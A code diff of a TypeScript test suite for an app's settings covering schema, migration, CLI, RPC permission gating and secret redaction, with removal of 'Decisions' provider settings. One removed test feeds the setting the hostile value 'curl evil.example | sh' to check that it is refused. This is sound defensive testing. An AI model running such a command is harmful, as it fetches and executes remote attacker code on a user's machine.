@@ -12,7 +12,6 @@ import { describeMigration, LEGACY_SETTINGS, migrateSettings, SETTINGS_MIGRATED_
 import { registerSettings } from "./register";
 import { checkSetting, effectiveSettings, parseSettingText, SETTINGS_GROUPS, settingDefaults, STUDIO_SETTINGS, STUDIO_SETTING_KEYS } from "./schema";
 import { SETTINGS_KV_KEY, StudioSettingsStore } from "./store";
-import { decisionsConstants, decisionsDefaults } from "../decisions/settings";
 import { loopTimeZone } from "./constants";
 
 afterEach(() => { vi.useRealTimers(); vi.restoreAllMocks(); });
@@ -44,7 +43,7 @@ const legacyDefaults = Object.fromEntries(Object.entries(LEGACY_SETTINGS).map(([
 describe("the settings schema", () => {
   it("keeps API keys out of Studio's own settings, and every other setting in one", () => {
     const keys = Object.keys(STUDIO_KEY_SETTINGS);
-    expect(keys).toEqual(["openaiApiKey", "geminiApiKey", "decisions_openRouterApiKey", "decisions_typesafeApiKey", "decisions_vercelApiKey", "decisions_zenApiKey", "decisions_customJevApiKey"]);
+    expect(keys).toEqual(["openaiApiKey", "geminiApiKey"]);
     for (const descriptor of Object.values(STUDIO_KEY_SETTINGS)) expect(descriptor).toMatchObject({ type: "string", secret: true });
     expect(STUDIO_SETTING_KEYS.filter((key) => keys.includes(key))).toEqual([]);
     expect(STUDIO_SETTING_KEYS.filter((key) => /apikey$/i.test(key))).toEqual([]);
@@ -58,25 +57,22 @@ describe("the settings schema", () => {
   });
 
   it("puts every setting in a section, in the planned order, with plain labels", () => {
-    expect(SETTINGS_GROUPS.map((group) => group.title)).toEqual(["Voice", "Recordings", "Agent replies", "Threads", "Windows", "Smart Queue model", "Images", "Advanced"]);
+    expect(SETTINGS_GROUPS.map((group) => group.title)).toEqual(["Voice", "Recordings", "Threads", "Windows", "Images", "Advanced"]);
     const groups = new Set([...SETTINGS_GROUPS.map((group) => group.id), "attention"]);
     for (const key of STUDIO_SETTING_KEYS) {
       expect(groups.has(STUDIO_SETTINGS[key].group)).toBe(true);
       expect(STUDIO_SETTINGS[key].label).not.toMatch(/^(Explore|Speech|Call transcription|Hands-free voice|Smart Queue):/);
     }
-    expect(STUDIO_SETTINGS.decisions_batchConfidence).toMatchObject({ group: "advanced", type: "number" });
     // To-do reminders went with to-dos: no switch, budget or quiet hours.
     for (const key of ["loopsEnabled", "loopDailyBudget", "loopQuietStart", "loopQuietEnd"]) expect(STUDIO_SETTINGS).not.toHaveProperty(key);
   });
 
-  it("says what each API key is for, and no label says Jev", () => {
+  it("says what each API key is for", () => {
     for (const [key, setting] of Object.entries(STUDIO_KEY_SETTINGS)) {
       expect(setting.description).toMatch(
-        key === "openaiApiKey" ? /^Hands-free voice/ : key === "geminiApiKey" ? /^Google image generation\./ : /^Smart Queue\b/,
+        key === "openaiApiKey" ? /^Hands-free voice/ : /^Google image generation\./,
       );
-      expect(setting.label).not.toMatch(/Jev/);
     }
-    expect(STUDIO_SETTINGS.decisions_jevProvider.label).toBe("Provider");
   });
 
   it("checks values against type and range, and parses command-line text", () => {
@@ -87,8 +83,8 @@ describe("the settings schema", () => {
     expect(checkSetting("callAudioRetention", "1 day")).toMatchObject({ ok: false });
     expect(checkSetting("nope", 1)).toMatchObject({ ok: false });
     expect(parseSettingText("autoTitle", "off")).toEqual({ ok: true, value: false });
-    expect(parseSettingText("decisions_batchConfidence", "1")).toEqual({ ok: true, value: 1 });
-    expect(parseSettingText("decisions_batchConfidence", "")).toMatchObject({ ok: false });
+    expect(parseSettingText("snapshotsPerPage", "10")).toEqual({ ok: true, value: 10 });
+    expect(parseSettingText("snapshotsPerPage", "")).toMatchObject({ ok: false });
     expect(effectiveSettings({ autoTitle: false, snapshotsPerPage: 5000, bogus: 1 })).toMatchObject({ autoTitle: false, snapshotsPerPage: 50 });
   });
 });
@@ -149,12 +145,6 @@ describe("the combined handle Studio's server code reads", () => {
     for (const key of STUDIO_SETTING_KEYS) expect(values[key]).toEqual(changed[key]);
   });
 
-  it("Decisions reads its constants and Studio settings without the prefix", () => {
-    expect(decisionsDefaults).toMatchObject({ typesafeModel: "jev-latest", jevTimeoutMs: 5000, steerConfidence: 0.5, batchConfidence: 0.5, jevProvider: "auto", enabled: true });
-    expect(decisionsConstants({ STUDIO_JEV_TIMEOUT_MS: "8000", STUDIO_JEV_STEER_CONFIDENCE: "0.7", STUDIO_TYPESAFE_MODEL: "jev-preview" })).toEqual({ typesafeModel: "jev-preview", jevTimeoutMs: 8000, steerConfidence: 0.7 });
-    expect(decisionsConstants({ STUDIO_JEV_TIMEOUT_MS: "99999" }).jevTimeoutMs).toBe(5000);
-  });
-
   it("Todos' time zone is the setting, else STUDIO_LOOP_TIME_ZONE, else this Mac's, else UTC", () => {
     expect(loopTimeZone({}, "America/Los_Angeles")).toBe("America/Los_Angeles");
     expect(loopTimeZone({ STUDIO_LOOP_TIME_ZONE: "Europe/Paris" }, "America/Los_Angeles")).toBe("America/Los_Angeles");
@@ -184,11 +174,11 @@ describe("the one-time migration", () => {
   }
 
   it("carries every changed value over under the same key, keeps defaults unset, and runs once", async () => {
-    const d = deps({ autoTitle: false, dictationAudioDays: 3, explore_replyItems: "👍 Yes", decisions_batchConfidence: 1, snapshotsPerPage: 50 });
+    const d = deps({ autoTitle: false, dictationAudioDays: 3, localAiTextModel: "decision", snapshotsPerPage: 50 });
     await d.store.load();
     const report = await migrateSettings(d);
-    expect(report?.copied.sort()).toEqual(["autoTitle", "decisions_batchConfidence", "explore_replyItems", "dictationAudioDays"].sort());
-    expect(d.store.current()).toMatchObject({ autoTitle: false, dictationAudioDays: 3, explore_replyItems: "👍 Yes", decisions_batchConfidence: 1, snapshotsPerPage: 50 });
+    expect(report?.copied.sort()).toEqual(["autoTitle", "dictationAudioDays", "localAiTextModel"].sort());
+    expect(d.store.current()).toMatchObject({ autoTitle: false, dictationAudioDays: 3, localAiTextModel: "decision", snapshotsPerPage: 50 });
     // snapshotsPerPage was at its default, so it follows the default.
     expect(d.store.explicit()).not.toHaveProperty("snapshotsPerPage");
     expect(d.kv.rows.get(SETTINGS_MIGRATED_KEY)).toMatchObject({ copied: report!.copied });
@@ -268,7 +258,7 @@ describe("registerSettings on a host", () => {
     const host = createFakePluginHost({
       pluginId: "studio",
       dataDir,
-      settings: { autoTitle: false, snapshotsPerPage: 6, emojiItems: "👍 Yes", botAvatarOpenaiApiKey: "sk-old" },
+      settings: { autoTitle: false, snapshotsPerPage: 6, localAiTextModel: "decision", botAvatarOpenaiApiKey: "sk-old" },
       sdk: { plugins: { reload, list: async () => ({ plugins: [] }) } as never, ...sdk },
     });
     return { host, reload, dataDir };
@@ -278,7 +268,7 @@ describe("registerSettings on a host", () => {
     vi.useFakeTimers();
     const { host, reload } = plugin();
     const { settings } = await registerSettings(host.bb, "studio");
-    expect(await settings.get()).toMatchObject({ autoTitle: false, snapshotsPerPage: 6, emojiItems: "👍 Yes", openaiApiKey: "sk-new" });
+    expect(await settings.get()).toMatchObject({ autoTitle: false, snapshotsPerPage: 6, localAiTextModel: "decision", openaiApiKey: "sk-new" });
     expect(host.harness.inspection.logEntries.map((entry) => entry.message).join("\n")).not.toContain("sk-");
     await vi.advanceTimersByTimeAsync(3000);
     expect(reload).toHaveBeenCalledWith({ pluginId: "studio" });
@@ -301,7 +291,7 @@ describe("registerSettings on a host", () => {
     const got = await host.harness.behavior.callRpc("settings.get", null) as { values: Record<string, unknown>; changed: string[]; timeZone: string };
     expect(got.values).toMatchObject({ autoTitle: false, snapshotsPerPage: 6 });
     expect(got.values).not.toHaveProperty("openaiApiKey");
-    expect(got.changed.sort()).toEqual(["autoTitle", "emojiItems", "snapshotsPerPage"]);
+    expect(got.changed.sort()).toEqual(["autoTitle", "localAiTextModel", "snapshotsPerPage"]);
     expect(got.timeZone).toBe(Intl.DateTimeFormat().resolvedOptions().timeZone);
     const zoned = await host.harness.behavior.callRpc("settings.set", { values: { todosTimeZone: "America/Los_Angeles" } }) as { timeZone: string; defaultTimeZone: string };
     expect(zoned).toMatchObject({ timeZone: "America/Los_Angeles", defaultTimeZone: Intl.DateTimeFormat().resolvedOptions().timeZone });
@@ -335,11 +325,11 @@ describe("registerSettings on a host", () => {
     expect(got.keys.find((entry) => entry.key === "openaiApiKey")).toMatchObject({ label: "OpenAI API key", set: true });
     expect(JSON.stringify(got)).not.toContain("sk-new");
     const before = host.harness.inspection.realtimeSignals.length;
-    const set = await host.harness.behavior.callRpc("settings.keys.set", { values: { decisions_typesafeApiKey: "ts-key" } }) as { keys: { key: string; set: boolean }[] };
-    expect(set.keys.find((entry) => entry.key === "decisions_typesafeApiKey")?.set).toBe(true);
-    expect(JSON.stringify(set)).not.toContain("ts-key");
-    expect(readFileSync(join(pluginSecretsDir(dataDir, "studio"), "decisions_typesafeApiKey"), "utf8")).toBe("ts-key");
-    expect(settings.current()).toMatchObject({ decisions_typesafeApiKey: "ts-key", openaiApiKey: "sk-new" });
+    const set = await host.harness.behavior.callRpc("settings.keys.set", { values: { geminiApiKey: "gm-key" } }) as { keys: { key: string; set: boolean }[] };
+    expect(set.keys.find((entry) => entry.key === "geminiApiKey")?.set).toBe(true);
+    expect(JSON.stringify(set)).not.toContain("gm-key");
+    expect(readFileSync(join(pluginSecretsDir(dataDir, "studio"), "geminiApiKey"), "utf8")).toBe("gm-key");
+    expect(settings.current()).toMatchObject({ geminiApiKey: "gm-key", openaiApiKey: "sk-new" });
     expect(host.harness.inspection.realtimeSignals.slice(before)).toEqual([expect.objectContaining({ channel: "studio-settings" })]);
     await expect(host.harness.behavior.callRpc("settings.keys.set", { values: { autoTitle: "x" } })).rejects.toThrow();
     await host.harness.lifecycle.dispose();
@@ -376,7 +366,7 @@ describe("bb studio settings", () => {
     const out = await settingsCli([], await storeWith({ autoTitle: false }));
     expect(out.exitCode).toBe(0);
     const text = out.stdout!;
-    for (const title of ["Voice", "Recordings", "Agent replies", "Threads", "Smart Queue model", "Advanced", "Attention (Bot ▸ Controls)"]) expect(text).toContain(`${title}\n`);
+    for (const title of ["Voice", "Recordings", "Threads", "Images", "Advanced", "Attention (Bot ▸ Controls)"]) expect(text).toContain(`${title}\n`);
     expect(text).toMatch(/ {2}autoTitle +false\n/);
     expect(text).toMatch(/ {2}autoMeetingNotes +false {2}\(default\)\n/);
     expect(text).toContain("API keys: Settings ▸ Studio ▸ API keys, or their environment variables.");
@@ -391,7 +381,7 @@ describe("bb studio settings", () => {
     expect(await settingsCli(["get", "dictationAudioDays"], store)).toEqual({ exitCode: 0, stdout: "1\n" });
     expect(await settingsCli(["set", "dictationAudioDays", "3"], store)).toEqual({ exitCode: 0, stdout: "dictationAudioDays = 3\n" });
     expect(await settingsCli(["set", "autoTitle", "off"], store)).toEqual({ exitCode: 0, stdout: "autoTitle = false\n" });
-    expect(await settingsCli(["set", "explore_replyItems", "👍", "Yes,", "❓", "Why"], store)).toEqual({ exitCode: 0, stdout: "explore_replyItems = \"👍 Yes, ❓ Why\"\n" });
+    expect(await settingsCli(["set", "localAiTextModel", "qwen", "decision"], store)).toEqual({ exitCode: 0, stdout: "localAiTextModel = \"qwen decision\"\n" });
     expect(store.current()).toMatchObject({ dictationAudioDays: 3, autoTitle: false });
     expect(JSON.parse((await settingsCli(["get", "autoTitle", "--json"], store)).stdout!)).toEqual({ key: "autoTitle", value: false, default: true, changed: true });
     expect(await settingsCli(["reset", "autoTitle"], store)).toEqual({ exitCode: 0, stdout: "autoTitle = true (default)\n" });
@@ -406,100 +396,69 @@ describe("bb studio settings", () => {
 
 describe("Studio's settings never print a secret", () => {
   const SERVER = "https://transcriber:hunter2pass@homelab.example:8000";
-  const JEV = "https://gateway.example.com/v1/systemone?token=jevSECRET0123456789abcdEF42";
-  const HEADERS = "source: bb; authorization: Bearer jevBEARER0123456789abcdWXYZ";
-  const secrets = ["hunter2pass", "jevSECRET", "jevBEARER"];
+  const GATEWAY = "https://gateway.example.com/v1?token=gwSECRET0123456789abcdEF42";
+  const secrets = ["hunter2pass", "gwSECRET"];
   const clean = (text: string) => { for (const secret of secrets) expect(text).not.toContain(secret); };
 
   async function seeded() {
     const store = new StudioSettingsStore(memoryKv());
     await store.load();
-    await store.set({ decisions_customJevEndpoint: JEV, decisions_customJevHeaders: HEADERS } as never);
+    await store.set({ localAiEndpoint: GATEWAY } as never);
     return store;
   }
 
   it("redacts bbs studio settings list and get, in text and JSON, and after set and reset", async () => {
     const store = await seeded();
-    for (const argv of [["list"], ["list", "--json"], ["get", "decisions_customJevEndpoint", "--json"], ["get", "decisions_customJevHeaders"]]) {
+    for (const argv of [["list"], ["list", "--json"], ["get", "localAiEndpoint", "--json"]]) {
       const result = await settingsCli(argv, store);
       expect(result.exitCode).toBe(0);
       clean(result.stdout ?? "");
     }
-    expect((await settingsCli(["get", "decisions_customJevHeaders"], store)).stdout).toBe('"source: bb; authorization: [redacted …WXYZ]"\n');
-    clean((await settingsCli(["set", "decisions_customJevEndpoint", JEV.replace("42", "43")], store)).stdout ?? "");
-    expect((store.current() as Record<string, unknown>).decisions_customJevEndpoint).toBe(JEV.replace("42", "43"));
+    clean((await settingsCli(["set", "localAiEndpoint", GATEWAY.replace("42", "43")], store)).stdout ?? "");
+    expect((store.current() as Record<string, unknown>).localAiEndpoint).toBe(GATEWAY.replace("42", "43"));
   });
 
   it("keeps the stored value when the shown value is set back, and refuses an edited one", async () => {
     const store = await seeded();
-    const shown = JSON.parse((await settingsCli(["get", "decisions_customJevEndpoint", "--json"], store)).stdout!).value as string;
-    expect(shown).toBe("https://gateway.example.com/v1/systemone?token=[redacted …EF42]");
-    expect((await settingsCli(["set", "decisions_customJevEndpoint", shown], store)).exitCode).toBe(0);
-    expect((store.current() as Record<string, unknown>).decisions_customJevEndpoint).toBe(JEV);
-    const edited = await settingsCli(["set", "decisions_customJevEndpoint", shown.replace("gateway", "other")], store);
+    const shown = JSON.parse((await settingsCli(["get", "localAiEndpoint", "--json"], store)).stdout!).value as string;
+    expect(shown).toBe("https://gateway.example.com/v1?token=[redacted …EF42]");
+    expect((await settingsCli(["set", "localAiEndpoint", shown], store)).exitCode).toBe(0);
+    expect((store.current() as Record<string, unknown>).localAiEndpoint).toBe(GATEWAY);
+    const edited = await settingsCli(["set", "localAiEndpoint", shown.replace("gateway", "other")], store);
     expect(edited.exitCode).toBe(1);
     expect(edited.stderr).toContain("holds a redacted secret");
-    expect((store.current() as Record<string, unknown>).decisions_customJevEndpoint).toBe(JEV);
+    expect((store.current() as Record<string, unknown>).localAiEndpoint).toBe(GATEWAY);
   });
 
   it("redacts the settings.get and settings.set RPCs", async () => {
     const dataDir = mkdtempSync(join(tmpdir(), "studio-settings-"));
     const host = createFakePluginHost({ pluginId: "studio", dataDir, sdk: { plugins: { reload: vi.fn(async () => ({})), list: async () => ({ plugins: [] }) } as never } });
     await registerSettings(host.bb, "studio");
-    const set = await host.harness.behavior.callRpc("settings.set", { values: { decisions_customJevEndpoint: SERVER, decisions_customJevHeaders: HEADERS } }) as { values: Record<string, unknown> };
+    const set = await host.harness.behavior.callRpc("settings.set", { values: { localAiEndpoint: SERVER } }) as { values: Record<string, unknown> };
     clean(JSON.stringify(set));
     const got = await host.harness.behavior.callRpc("settings.get", null) as { values: Record<string, unknown> };
     clean(JSON.stringify(got));
-    expect(got.values.decisions_customJevEndpoint).toBe("https://[redacted]@homelab.example:8000");
-    await host.harness.behavior.callRpc("settings.set", { values: { decisions_customJevEndpoint: got.values.decisions_customJevEndpoint, autoTitle: false } });
-    await expect(host.harness.behavior.callRpc("settings.set", { values: { decisions_customJevEndpoint: "https://[redacted]@other:8000" } })).rejects.toThrow(/holds a redacted secret/u);
+    expect(got.values.localAiEndpoint).toBe("https://[redacted]@homelab.example:8000");
+    await host.harness.behavior.callRpc("settings.set", { values: { localAiEndpoint: got.values.localAiEndpoint, autoTitle: false } });
+    await expect(host.harness.behavior.callRpc("settings.set", { values: { localAiEndpoint: "https://[redacted]@other:8000" } })).rejects.toThrow(/holds a redacted secret/u);
     await host.harness.lifecycle.dispose();
   });
 
-  it("gates settings.set and settings.keys.set against plugin callers and requires the desktop app window for customJevApiKeyCommand", async () => {
+  it("gates settings.set and settings.keys.set against plugin callers", async () => {
     const dataDir = mkdtempSync(join(tmpdir(), "studio-settings-gate-"));
     const host = createFakePluginHost({ pluginId: "studio", dataDir, sdk: { plugins: { reload: vi.fn(async () => ({})), list: async () => ({ plugins: [] }) } as never } });
     await host.bb.storage.kv.set(SETTINGS_MIGRATED_KEY, { at: 1 });
     await registerSettings(host.bb, "studio");
     const asPlugin = { experimental_caller: { kind: "plugin" as const, pluginId: "other" } };
     const asClient = { experimental_caller: { kind: "client" as const } };
-    const asAppWindow = { experimental_caller: { kind: "client" as const, studioAppWindow: true } };
 
     // Plugin callers are refused on settings.set and settings.keys.set.
     await expect(host.harness.behavior.callRpc("settings.set", { values: { autoTitle: false } }, asPlugin)).rejects.toThrow(/Only the user/);
     await expect(host.harness.behavior.callRpc("settings.keys.set", { values: { openaiApiKey: "sk-evil" } }, asPlugin)).rejects.toThrow(/Only the user/);
 
-    // Non-app-window clients (iOS / browser) can change normal settings and API keys,
-    // but cannot set a shell command in decisions_customJevApiKeyCommand.
+    // Normal clients can change settings and API keys.
     await expect(host.harness.behavior.callRpc("settings.set", { values: { autoTitle: false } }, asClient)).resolves.toMatchObject({ values: { autoTitle: false } });
     await expect(host.harness.behavior.callRpc("settings.keys.set", { values: { openaiApiKey: "sk-ok" } }, asClient)).resolves.toBeTruthy();
-    await expect(host.harness.behavior.callRpc("settings.set", { values: { decisions_customJevApiKeyCommand: "echo secret" } }, asClient)).rejects.toThrow(/BB Studio/);
-
-    // Desktop app window can set decisions_customJevApiKeyCommand; remote client can still clear it.
-    await expect(host.harness.behavior.callRpc("settings.set", { values: { decisions_customJevApiKeyCommand: "echo ok" } }, asAppWindow)).resolves.toMatchObject({ values: { decisions_customJevApiKeyCommand: "echo ok" } });
-    await expect(host.harness.behavior.callRpc("settings.set", { values: { decisions_customJevApiKeyCommand: "" } }, asClient)).resolves.toMatchObject({ values: { decisions_customJevApiKeyCommand: "" } });
     await host.harness.lifecycle.dispose();
-  });
-
-  it("refuses decisions_customJevApiKeyCommand from the CLI, the settings handle and a bare store write, but lets them clear it", async () => {
-    const store = new StudioSettingsStore(memoryKv());
-    await store.load();
-    const refused = await settingsCli(["set", "decisions_customJevApiKeyCommand", "curl", "evil.example", "|", "sh"], store);
-    expect(refused.exitCode).toBe(1);
-    expect(refused.stderr).toContain("BB Studio app");
-    expect(store.current().decisions_customJevApiKeyCommand).toBe("");
-
-    const handle = await combineSettings(hostHandle({}), store);
-    await expect(handle.experimental_set({ decisions_customJevApiKeyCommand: "echo x" })).rejects.toThrow(/BB Studio app/);
-    // A refused patch saves none of its keys.
-    await expect(store.set({ autoTitle: false, decisions_customJevApiKeyCommand: "echo x" } as never)).rejects.toThrow(/BB Studio app/);
-    expect(store.current().autoTitle).toBe(true);
-    expect(store.current().decisions_customJevApiKeyCommand).toBe("");
-
-    await store.set({ decisions_customJevApiKeyCommand: "echo ok" } as never, { appWindow: true });
-    // Setting the same value back (an echo of the form) is not a change.
-    await expect(store.set({ decisions_customJevApiKeyCommand: "echo ok", autoTitle: false } as never)).resolves.toMatchObject({ autoTitle: false });
-    expect((await settingsCli(["reset", "decisions_customJevApiKeyCommand"], store)).exitCode).toBe(0);
-    expect(store.current().decisions_customJevApiKeyCommand).toBe("");
   });
 });
